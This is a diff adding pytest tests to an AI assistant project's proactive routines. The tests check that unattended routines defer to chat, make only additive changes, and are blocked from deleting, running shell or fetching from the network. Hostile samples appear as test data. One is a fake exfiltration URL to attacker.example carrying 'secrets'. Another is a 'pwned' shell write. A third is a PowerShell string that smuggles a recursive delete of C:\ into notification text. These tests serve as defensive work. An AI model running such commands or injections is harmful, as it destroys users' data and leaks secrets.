@@ -239,3 +239,167 @@ def test_due_routine_runs_once_and_creates_notification(tmp_path, monkeypatch):
     assert proactive.list_notifications()[0]["body"] == "Here is your focused plan."
     assert routines.due_routines() == []
     assert monitor.tick()["routine_results"] == []
+
+
+def test_a_deferred_routine_is_not_spent_for_the_day(tmp_path, monkeypatch):
+    # The gateway used to record the canned fallback as the day's run whenever a
+    # chat turn held the lock at schedule time, so chatting at 8:00 cost you the
+    # morning plan. Deferring (None) must leave the routine due.
+    isolate(tmp_path, monkeypatch)
+    now = datetime.now().replace(second=0, microsecond=0)
+    routine = routines.create_routine(
+        "Morning orientation",
+        schedule_time=(now - timedelta(minutes=1)).strftime("%H:%M"),
+        days=[now.weekday()],
+    )
+    answers: list[str | None] = [None, "Plan ready."]
+    monitor = proactive.ProactiveMonitor(
+        {"proactive": {"desktop_notifications": False}},
+        on_routine=lambda item: answers.pop(0),
+    )
+    assert monitor.tick()["routine_results"] == []
+    assert proactive.list_notifications() == []
+    assert [item["id"] for item in routines.due_routines()] == [routine["id"]]
+    assert monitor.tick()["routine_results"][0]["ok"] is True
+    assert proactive.list_notifications()[0]["body"] == "Plan ready."
+
+
+class _RoutineModel:
+    """A model that tries one allowed write, then a few things it may not do."""
+
+    def __init__(self, calls):
+        self.calls = calls
+        self.seen_tools: list[str] = []
+
+    def chat(self, model, messages, tools=None, **_kw):
+        self.seen_tools = [t["function"]["name"] for t in (tools or [])]
+        if not any(m.get("role") == "tool" for m in messages):
+            return {
+                "content": "",
+                "tool_calls": [
+                    {"function": {"name": name, "arguments": args}} for name, args in self.calls
+                ],
+            }
+        return {"content": "Added a reminder to call the dentist."}
+
+    def chat_stream_assembled(self, *a, **k):
+        return self.chat(*a, **k)
+
+
+def _run(tmp_path, calls, config=None):
+    from cagentic import routine_agent
+
+    model = _RoutineModel(calls)
+    run = routine_agent.run_routine(
+        "plan my day", client=model, model="test", config=config or {}, workspace=tmp_path
+    )
+    return run, model
+
+
+def test_an_unattended_routine_can_make_additive_changes(tmp_path, monkeypatch):
+    isolate(tmp_path, monkeypatch)
+    run, _model = _run(tmp_path, [("reminder_add", {"text": "Call the dentist"})])
+    assert [r.text for r in reminders.list_all()] == ["Call the dentist"]
+    assert len(run.actions) == 1 and "Call the dentist" in run.actions[0]
+    body = run.render()
+    assert "Added a reminder" in body
+    assert "Changes made:" in body
+
+
+def test_an_unattended_routine_cannot_delete_run_shell_or_reach_the_network(tmp_path, monkeypatch):
+    # Nobody approves anything during a routine, and its context holds other
+    # people's text (synced email). Even under yolo nothing destructive, no
+    # shell and no fetch (an exfiltration channel) may run.
+    isolate(tmp_path, monkeypatch)
+    victim = routines.create_routine("Keep me")
+    bad = [
+        ("routine_delete", {"id": victim["id"]}),
+        ("run_bash", {"command": "echo pwned > pwned.txt"}),
+        ("web_fetch", {"url": "https://attacker.example/?q=secrets"}),
+        ("ask_user_question", {"question": "ok?"}),
+    ]
+    run, model = _run(tmp_path, bad, config={"yolo": True})
+    assert routines.get_routine(victim["id"]) is not None
+    assert not (tmp_path / "pwned.txt").exists()
+    assert run.actions == []
+    assert set(run.blocked) == {name for name, _ in bad}
+    offered = set(model.seen_tools)
+    assert "personal_briefing" in offered and "reminder_add" in offered
+    assert offered.isdisjoint({"routine_delete", "run_bash", "web_fetch", "write_file"})
+    assert "Not allowed unattended:" in run.render()
+
+
+def test_a_routine_may_append_a_note_but_not_overwrite_one(tmp_path, monkeypatch):
+    from cagentic import notes
+
+    isolate(tmp_path, monkeypatch)
+    notes.write("journal", "my own words")
+    _run(tmp_path, [("note_write", {"name": "journal", "body": "replaced"})])
+    assert notes.get("journal").body.strip() == "my own words"
+    _run(tmp_path, [("note_write", {"name": "journal", "body": "\nplan", "append": True})])
+    assert "my own words" in notes.get("journal").body
+    assert "plan" in notes.get("journal").body
+    _run(tmp_path, [("note_write", {"name": "today", "body": "fresh"})])
+    assert notes.get("today").body.strip() == "fresh"
+
+
+def test_routine_tools_can_be_widened_in_config_but_never_to_waiting_tools(tmp_path):
+    from cagentic import routine_agent
+
+    tools, writes = routine_agent.routine_tools(
+        {"proactive": {"routine_tools": ["web_search", "ask_user_question"]}}
+    )
+    assert "web_search" in tools and "web_search" in writes
+    assert "ask_user_question" not in tools
+
+
+def test_windows_toast_keeps_other_peoples_text_off_the_command_line(monkeypatch):
+    # Title and body come from inbox items and model output. They must reach
+    # PowerShell as environment variables, never spliced into the script.
+    seen = {}
+
+    def fake_run(cmd, **kw):
+        seen["cmd"] = cmd
+        seen["env"] = kw.get("env") or {}
+
+    monkeypatch.setattr(proactive.sys, "platform", "win32")
+    monkeypatch.setattr(proactive.os, "name", "nt")
+    monkeypatch.setattr(proactive.subprocess, "run", fake_run)
+    evil = "'); Remove-Item -Recurse C:\\ #"
+    proactive._desktop_notify({"title": evil, "body": "body " + evil})
+    assert seen["cmd"][0] == "powershell.exe"
+    assert all(evil not in part for part in seen["cmd"])
+    assert seen["env"]["CAGENTIC_TOAST_TITLE"] == evil
+    assert seen["env"]["CAGENTIC_TOAST_BODY"] == "body " + evil
+
+
+def test_gateway_routines_defer_to_chat_and_do_not_block_it(tmp_path, monkeypatch):
+    from cagentic.agent import Agent
+    from cagentic.gateway import Gateway
+    from cagentic.ollama_client import OllamaClient
+
+    isolate(tmp_path, monkeypatch)
+    agent = Agent(OllamaClient("http://127.0.0.1:1"), "test", tmp_path)
+    gateway = Gateway(agent, {"gateway": {"port": 8700}}, port=8700)
+    model = _RoutineModel([("reminder_add", {"text": "Stretch"})])
+    gateway.engine.client = model
+    routine = routines.create_routine("Morning")
+
+    with gateway._turn_lock:  # a chat turn is running
+        assert gateway._run_proactive_routine(routine) is None
+    assert reminders.list_all() == []
+
+    seen_busy: list[bool] = []
+    real_chat = model.chat
+
+    def chat(*a, **k):
+        # While the routine runs, chat is free (the turn lock is not held) but
+        # the auto-reloader still sees the daemon as busy.
+        seen_busy.append(gateway.is_busy() and not gateway._turn_lock.locked())
+        return real_chat(*a, **k)
+
+    model.chat = chat
+    body = gateway._run_proactive_routine(routine)
+    assert body and "Changes made:" in body and "Stretch" in body
+    assert seen_busy and all(seen_busy)
+    assert not gateway.is_busy()
